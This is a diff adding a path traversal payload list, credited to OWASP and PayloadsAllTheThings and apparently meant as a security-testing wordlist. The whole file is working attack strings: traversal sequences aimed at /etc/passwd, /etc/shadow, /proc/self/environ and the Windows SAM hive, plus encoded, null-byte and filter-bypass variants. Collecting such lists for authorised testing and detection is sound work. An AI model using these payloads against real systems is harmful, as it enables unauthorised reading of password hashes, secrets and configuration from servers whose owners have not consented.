@@ -1,0 +1,47 @@
+# Path Traversal Payloads — Reference
+# Source: OWASP + PayloadsAllTheThings
+
+# Basic
+../
+../../
+../../../
+../../../../
+../../../../../
+
+# Common targets (Linux)
+../../../etc/passwd
+../../../etc/shadow
+../../../etc/hosts
+../../../proc/self/environ
+../../../proc/self/cmdline
+
+# Common targets (Windows)
+..\..\..\windows\win.ini
+..\..\..\windows\system32\config\sam
+..\..\..\boot.ini
+
+# URL encoding
+..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+..%252f..%252f..%252fetc%252fpasswd
+..%c0%af..%c0%af..%c0%afetc/passwd
+
+# Double encoding
+%252e%252e%252f
+..%25252f..%25252f
+
+# Null byte (legacy)
+../../../etc/passwd%00
+../../../etc/passwd%00.png
+../../../etc/passwd%00.jpg
+
+# Bypass filters
+....//....//....//etc/passwd
+..;/..;/..;/etc/passwd
+..\/..\/..\/etc/passwd
+
+# Absolute path
+/etc/passwd
+/etc/shadow
+/proc/version
+/proc/self/environ
